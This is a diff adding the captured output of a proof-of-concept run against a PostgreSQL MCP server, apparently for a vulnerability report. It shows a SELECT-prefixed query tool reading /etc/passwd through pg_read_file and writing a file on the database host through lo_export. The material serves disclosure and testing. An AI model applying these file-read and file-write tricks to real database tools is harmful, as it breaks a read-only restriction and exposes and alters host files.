@@ -1,0 +1,15 @@
+# Captured 2026-12-14 on Ubuntu 24.04, Python 3.12 (case venv).
+# Command: python poc.py
+[1/4] staging the large object
+[2/4] starting postgres-mcp-server
+tools: 239 available; target present: True
+[3/4] calling PostgreSQL_execute_select_query
+tool response: {
+  "rows": [
+    {
+      "passwd": "root:x:0:0:root:/root:/bin/sh\nbin:x:1:1:bin:/bin:/sbin/nologin\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\nlp:x:4:7:lp:/var/spool/lpd:/sbin/nologin\nsync:x:5:0:sync:/sbin:/bin/sync\nshutdown:x:6:0:shutdown:/sbin:/sbin/shutdown\nhalt:x:7:0:halt:/sbin:/sbin/halt\nmail:x:8:12:mail:/var/mail:/sbin/nologin\nnews:x:9:13:news:/usr/lib/news:/sbin/nologin\nuucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin\ncron:x:16:16:cron:/var/spool/cron:/sbin/nologin\nftp:x:21:21::/var/lib/ftp:/sbin/nologin\nsshd:x:22:22:sshd:/dev/null:/sbin/nologin\ngames:x:35:35:games:/usr/g
+[4/4] checking the effects
+pg_read_file('/etc/passwd') in response: True
+lo_export wrote '/tmp/d3-004-94cc5e97.txt': 'PWNED'
+PASS: a SELECT-prefixed query read /etc/passwd and wrote a file on the DB host
+
